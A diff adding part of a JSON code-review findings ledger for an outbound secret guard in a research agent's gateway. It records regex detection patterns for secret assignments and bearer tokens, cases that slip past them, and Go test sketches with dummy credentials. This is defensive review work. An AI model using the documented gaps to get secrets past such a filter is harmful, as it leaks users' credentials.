+          "sketch": "func TestRouter_IndexFailureReasonIsNotPlainRejected(t *testing.T) {\n\tsrc := failingSource{err: errors.New(\"git ls-files: exit status 128: fatal: detected dubious ownership\")}\n\tg := guard.New(guard.NewDetector(guard.DefaultRules(), nil), guard.NewIndex(src, 80), guard.NewPolicy(guard.Settings{}, nil))\n\tr := newRouterWithProviders(t, g.Decorator(), okProvider(\"p1\"), okProvider(\"p2\"))\n\t_, err := r.Route(context.Background(), provider.Query{Class: provider.ClassWeb, Text: \"golang context\"})\n\tvar all *router.AllFailedError\n\trequire.ErrorAs(t, err, &all)\n\tfor _, f := range all.Failures {\n\t\t// expected: a reason that names the guard failure (or the call fails with the wrapped cause), not the generic 'rejected'\n\t\trequire.NotEqual(t, router.ReasonRejected, f.Reason)\n\t}\n}"
+        },
+        "rule": "standards/coding-standards.md#error-handling",
+        "severity": "medium",
+        "spec_ref": "outbound-code-fragment-guard#AC-1",
+        "title": "Fragment index failure turns every search into 'rejected' with the cause lost",
+        "trigger": "Run the server in a repository whose directory is owned by another uid (container with a mounted volume, CI runner): `git ls-files -z` exits 128 with 'fatal: detected dubious ownership in repository', GitSource.List returns an error (stderr does not contain 'not a git repository'), Index.Find returns it, CheckQuery wraps it at guard.go:78, and router.attempt maps it to Outcome{Reason: \"rejected\"} at router.go:343 for each provider in turn. Same with git not installed in the image."
+      },
+      "reporters": [
+        "edge-case"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "Decision by human at round 1: fix in round 2 (tests, then implementation); re-verified by round 2 verifiers",
+        "kind": "deferred",
+        "rationale": "Open decision resolved as fix; tracked in round 2",
+        "round": 1
+      },
+      "severity": "low",
+      "severity_reported": "medium",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "confirmed",
+        "votes": [
+          {
+            "lens": "independent",
+            "ref": "round-1/triage/f-eee2c13e7f3d.independent.json",
+            "verdict": "confirm"
+          }
+        ]
+      }
+    },
+    {
+      "advisory": true,
+      "baseline_state": "new",
+      "confidence": 0.8,
+      "fingerprint": "f5881e3bfc7ea1b6695cdedce1918dd8e4fc83f4e98d052e186dc53cfd0a96de",
+      "first_round": 2,
+      "fix_attempts": 0,
+      "group": "ceeff4cd95f0",
+      "history": [
+        {
+          "at": "2026-10-11T12:49:27Z",
+          "event": "ingested",
+          "round": 2
+        },
+        {
+          "at": "2026-10-11T12:51:58Z",
+          "detail": "accepted",
+          "event": "accepted",
+          "round": 2
+        }
+      ],
+      "id": "f-f5881e3bfc7e",
+      "last_seen_round": 2,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "false-positive",
+        "claim": "The keyword name pattern accepts any identifier that contains api_key, secret, token, passwd or password with any prefix and suffix, so configuration lines such as `\"tokenizer_class\": \"PreTrainedTokenizerFast\"` (quoted rule, no value check) or `tokenizer=xlm-roberta-large-finetuned-conll03-english` (unquoted rule, letters and digits) are rejected as secrets.",
+        "confidence": 0.8,
+        "evidence": [
+          {
+            "note": "quoted rule has no Accept filter; unquoted rule accepts any mixed letter/digit value of 20+ characters",
+            "ref": "internal/research/guard/secrets.go:59-60",
+            "role": "sink"
+          },
+          {
+            "note": "end the keyword at the end of the name, e.g. `(?:api[_-]?key|secret|token|passwd|password)(?:[_-]?(?:id|value|key))?[\"']?` instead of `\\w*`, or exclude names such as tokenizer*/tokens* explicitly",
+            "ref": "internal/research/guard/secrets.go:37",
+            "role": "missing-guard"
+          },
+          {
+            "note": "prose fixtures cover words around keywords but no identifier that only contains a keyword",
+            "ref": "internal/research/guard/secrets_extension_test.go:93-102",
+            "role": "test"
+          },
+          {
+            "note": "a clean query passes unchanged",
+            "ref": "memory-bank/intents/researcher-agent/units/research-gateway/stories/outbound-secret-guard.md:22",
+            "role": "spec"
+          }
+        ],
+        "impact": "A clean developer question is refused by every provider; the user has to find out that an allow-list entry for the value is needed. Low because the documented allow-list is the workaround and no data leaks; higher if such configuration snippets are a common query form for the users.",
+        "location": {
+          "file": "internal/research/guard/secrets.go",
+          "line_end": 37,
+          "line_start": 37,
+          "snippet": "const assignmentName = `(?i)(?:api[_-]?key|secret|token|passwd|password)\\w*[\"']?[ \\t]*[:=][ \\t]*`",
+          "symbol": ""
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Bound the name part of the generic rules to names that end in the keyword (optionally followed by a short qualifier such as _id or _value) so identifiers that merely contain a keyword are not treated as secret names, keeping the DB_PASSWORD and OPENAI_API_KEY cases flagged.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "func TestDetector_KeywordInsideIdentifierWithPlainValueIsClean(t *testing.T) {\n\td := guard.NewDetector(guard.DefaultRules(), nil)\n\tfor _, text := range []string{\n\t\t`\"tokenizer_class\": \"PreTrainedTokenizerFast\"`,\n\t\t\"tokenizer=xlm-roberta-large-finetuned-conll03-english\",\n\t} {\n\t\tid, found := d.Scan(text)\n\t\tassert.False(t, found, \"%s flagged by %s\", text, id)\n\t}\n}"
+        },
+        "rule": "outbound-secret-guard#AC-2",
+        "severity": "low",
+        "spec_ref": "outbound-secret-guard#AC-2",
+        "title": "Generic secret rules flag identifiers like tokenizer_class with plain values",
+        "trigger": "research_web_search with query `why does \"tokenizer_class\": \"PreTrainedTokenizerFast\" fail to load` (a line of a Hugging Face tokenizer_config.json): assignmentName matches `tokenizer_class\": `, the quoted value has 23 non-space characters, Detector.Scan returns generic-secret-assignment and every provider is skipped with secret-detected:generic-secret-assignment. Same for `tokenizer=xlm-roberta-large-finetuned-conll03-english` via generic-secret-unquoted (mixedValue true because of `03`)."
+      },
+      "reporters": [
+        "edge-case"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "",
+        "kind": "accepted",
+        "rationale": "Accepted by human at verify round 2 (see CP-C report)",
+        "round": 2
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    },
+    {
+      "advisory": false,
+      "baseline_state": "absent",
+      "confidence": 0.8,
+      "fingerprint": "f622643304edb0ff84f9b28b75fc33ed78511c734d84587b258f923fca01ab43",
+      "first_round": 1,
+      "fix_attempts": 0,
+      "group": "90df2cf52c08",
+      "history": [
+        {
+          "at": "2026-10-11T12:06:53Z",
+          "event": "ingested",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:10:28Z",
+          "detail": "confirmed",
+          "event": "voted",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:36:02Z",
+          "detail": "internal/research/guard/secrets_extension_test.go::TestDetector_PrefixedNamesWithQuotedValuesAreFlagged, internal/research/guard/secrets_extension_test.go::TestDetector_PrefixedNamesWithShortQuotedValuesAreClean",
+          "event": "linked-test",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:49:27Z",
+          "event": "fixed",
+          "round": 2
+        }
+      ],
+      "id": "f-f622643304ed",
+      "last_seen_round": 1,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "ac-not-met",
+        "claim": "The generic-secret-assignment pattern starts with \\b before the keyword, so a variable name in which the keyword follows an underscore (DB_PASSWORD, OPENAI_API_KEY, GITHUB_TOKEN, client_secret, access_token) never matches, and a quoted secret assigned to such a name leaves the machine unflagged unless it also has a vendor prefix.",
+        "confidence": 0.8,
+        "evidence": [
+          {
+            "note": "\\b before the keyword alternation; \\w* allows suffixes but nothing allows a prefix",
+            "ref": "internal/research/guard/secrets.go:29",
+            "role": "missing-guard"
+          },
+          {
+            "note": "a query field without a rule match passes the secret scan",
+            "ref": "internal/research/guard/guard.go:71-75",
+            "role": "sink"
+          },
+          {
+            "note": "generic api_key|secret|token|password = \"<20+ chars>\" assignment",
+            "ref": "memory-bank/bolts/research-gateway-guard/vc-01-plan.md:115-116",
+            "role": "spec"
+          },
+          {
+            "note": "the only generic fixture starts with api_key at a word boundary",
+            "ref": "internal/research/guard/helpers_test.go:32",
+            "role": "test"
+          }
+        ],
+        "impact": "Credentials pasted from .env files or CI configuration, the most common form in developer questions, reach external search providers; the plan describes the rule as a generic api_key|secret|token|password assignment, which these lines are. Severity would drop if the bolt owner decides that only names that start with the keyword are in scope.",
+        "location": {
+          "file": "internal/research/guard/secrets.go",
+          "line_end": 29,
+          "line_start": 29,
+          "snippet": "{\"generic-secret-assignment\", `(?i)\\b(?:api[_-]?key|secret|token|passwd|password)\\w*[\"']?\\s*[:=]\\s*[\"'][^\"'\\s]{20,}[\"']`},",
+          "symbol": "DefaultRules"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Let the generic rule accept keyword names with a prefix (for example an identifier part ending in the keyword) while keeping the 20-character value bound, and add fixtures for underscore-prefixed names.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "func TestCheckQuery_PrefixedSecretAssignmentRejected(t *testing.T) {\n\tg := newGuard(t, newMemSource(), 80, guard.Settings{})\n\tfor _, text := range []string{\n\t\t\"why does DB_PASSWORD=\\\"\" + \"Zx9Qw3Er5Ty7Ui1Op2As4Df6Gh8\" + \"\\\" fail\",\n\t\t\"OPENAI_API_KEY=\\\"\" + \"sk-proj-Zx9Qw3Er5Ty7Ui1Op2As4Df6Gh8\" + \"\\\"\",\n\t\t\"client_secret: \\\"\" + \"Zx9Qw3Er5Ty7Ui1Op2As4Df6Gh8\" + \"\\\"\",\n\t} {\n\t\trequireViolation(t, g.CheckQuery(t.Context(), webQuery(text)), guard.ReasonSecretDetected, \"secret-detected:generic-secret-assignment\")\n\t}\n}"
+        },
+        "rule": "outbound-secret-guard#AC-1",
+        "severity": "high",
+        "spec_ref": "outbound-secret-guard#AC-1",
+        "title": "Generic assignment rule misses prefixed names like DB_PASSWORD or OPENAI_API_KEY",
+        "trigger": "CheckQuery with Text `why does DB_PASSWORD=\"Zx9Qw3Er5Ty7Ui1Op2As4Df6Gh8\" fail` (or `OPENAI_API_KEY=\"sk-proj-Zx9Qw3Er5Ty7Ui1Op2As4Df6Gh8\"`): \\b between `_` and `P` does not hold in RE2 (both are word characters), no other default rule matches, CheckQuery returns nil and the router calls the provider with the secret; expected rejection with secret-detected:generic-secret-assignment."
+      },
+      "reporters": [
+        "functional"
+      ],
+      "repro_tests": [
+        "internal/research/guard/secrets_extension_test.go::TestDetector_PrefixedNamesWithQuotedValuesAreFlagged",
+        "internal/research/guard/secrets_extension_test.go::TestDetector_PrefixedNamesWithShortQuotedValuesAreClean"
+      ],
+      "resolution": {
+        "by": "gate",
+        "follow_up": "",
+        "kind": "fixed",
+        "rationale": "",
+        "round": 2
+      },
+      "severity": "high",
+      "severity_reported": "high",
+      "status": "FIXED",
+      "verification": {
+        "status": "confirmed",
+        "votes": [
+          {
+            "lens": "independent",
+            "ref": "round-1/triage/f-f622643304ed.independent.json",
+            "verdict": "confirm"
+          }
+        ]
+      }
+    },
+    {
+      "advisory": true,
+      "baseline_state": "new",
+      "confidence": 0.85,
+      "fingerprint": "f9b38422b01f32df540bdb15343386ed22d7cad5a2d627753c147779c774887e",
+      "first_round": 4,
+      "fix_attempts": 0,
+      "group": "c7a710b52007",
+      "history": [
+        {
+          "at": "2026-10-15T22:30:04Z",
+          "event": "ingested",
+          "round": 4
+        },
+        {
+          "at": "2026-10-16T00:53:51Z",
+          "detail": "deferred",
+          "event": "accepted",
+          "round": 4
+        }
+      ],
+      "id": "f-f9b38422b01f",
+      "last_seen_round": 4,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "missing-test",
+        "claim": "CheckFetch scans a fourth form unescapeLenient(spaced) that is the only form detecting a form-encoded base64 bearer token (Bearer+abc%2F...), but every round-4 and earlier CheckFetch case is already caught by the raw, percent-decoded or '+'-as-space form, so dropping or reordering the fourth form leaves all tests green.",
+        "confidence": 0.85,
+        "evidence": [
+          {
+            "note": "fourth form decodes '+' to space first, then %XX",
+            "ref": "internal/research/guard/guard.go:130-131",
+            "role": "missing-guard"
+          },
+          {
+            "note": "form-encoded cases have no percent escapes; the '+'-as-space form alone matches them",
+            "ref": "internal/research/guard/secrets_round4_test.go:40-62",
+            "role": "test"
+          },
+          {
+            "note": "literal '+' matches in the raw form, %2B in the percent-decoded form",
+            "ref": "internal/research/guard/secrets_round4_test.go:65-77",
+            "role": "test"
+          },
+          {
+            "note": "bearer value class excludes '%', so the undecoded form stops at the first escape",
+            "ref": "internal/research/guard/secrets.go:57",
+            "role": "rule"
+          },
+          {
+            "note": "URL with a secret in its query string is rejected the same way",
+            "ref": "memory-bank/intents/researcher-agent/units/research-gateway/stories/outbound-secret-guard.md:24",
+            "role": "spec"
+          }
+        ],
+        "impact": "The fix of f-1d0db768869e can regress for standard-encoded base64 bearer tokens (characters '/', '+', '=' percent-encoded) without a failing test; the main clause (form-encoded spaces) is asserted, so this is an untested case of AC-3.",
+        "location": {
+          "file": "internal/research/guard/guard.go",
+          "line_end": 131,
+          "line_start": 131,
+          "snippet": "for _, form := range []string{rawURL, unescapeLenient(rawURL), spaced, unescapeLenient(spaced)} {",
+          "symbol": "CheckFetch"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Pin the form-decoded representation with a case that needs both '+'-as-space and percent-decoding (a url.Values-encoded base64 bearer token), so removing or reordering that form fails a test.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "func TestCheckFetch_FormEncodedBase64BearerRejected(t *testing.T) {\n\tg := newGuard(t, newMemSource(), 80, guard.Settings{})\n\ttoken := \"abc/DEF+ghi=\" + \"JKLmnoPQRstuVWXyz0123456789\"\n\tquery := url.Values{\"auth\": {\"Bearer \" + token}}.Encode() // auth=Bearer+abc%2FDEF%2Bghi%3DJKL...\n\n\terr := g.CheckFetch(t.Context(), \"https://api.example.test/x?\"+query)\n\n\trequireViolation(t, err, guard.ReasonSecretDetected, \"secret-detected:\"+ruleBearer)\n\tassert.NotContains(t, err.Error(), token)\n}"
+        },
+        "rule": "outbound-secret-guard#AC-3",
+        "severity": "low",
+        "spec_ref": "outbound-secret-guard#AC-3",
+        "title": "Form-decoded fetch URL form is never the one that matches in any test",
+        "trigger": "Delete unescapeLenient(spaced) from guard.go:131, or compute it as strings.ReplaceAll(unescapeLenient(rawURL), \"+\", \" \"): secrets_round4_test.go (bearer and PEM values contain no percent escapes, base64 cases match in the raw or percent-decoded form), guard_test.go:181-245 and secrets_extension_test.go:119-137 all still pass, while research_fetch with `https://api.example.test/x?auth=Bearer+abc%2FDEF%2Bghi%3DJKLmnoPQRstuVWXyz0123456789` (url.Values.Encode of a base64 bearer token) is fetched: forms 1 and 2 keep '+' after Bearer (secrets.go:57 needs \\s), form 3 ends the token at the first '%' after three characters."
+      },
+      "reporters": [
+        "functional"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "guard polish",
+        "kind": "deferred",
+        "rationale": "Low severity polish",
+        "round": 4
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    }
+  ],
+  "rounds": [
+    {
+      "decision": "fix",
+      "load_bearing_open": 1,
+      "reasons": [
+        "open-load-bearing"
+      ],
+      "roles": {
+        "edge-case": "ok",
+        "functional": "ok",
+        "security": "ok"
+      },
+      "round": 1
+    },
+    {
+      "decision": "done",
+      "load_bearing_open": 0,
+      "reasons": [
+        "clean"
+      ],
+      "roles": {
+        "edge-case": "ok",
+        "functional": "ok",
+        "security": "ok"
+      },
+      "round": 2
+    },
+    {
+      "decision": "escalate",
+      "load_bearing_open": 0,
+      "reasons": [
+        "decision-needed"
+      ],
+      "roles": {
+        "edge-case": "ok",
+        "functional": "ok",
+        "security": "ok"
+      },
+      "round": 3
+    },
+    {
+      "decision": "done",
+      "load_bearing_open": 0,
+      "reasons": [
+        "clean"
+      ],
+      "roles": {
+        "edge-case": "ok",
+        "functional": "ok",
+        "security": "ok"
+      },
+      "round": 4
+    }
+  ],
+  "schema": "aidlc-findings-ledger/v1",
+  "suppressed": []
+}
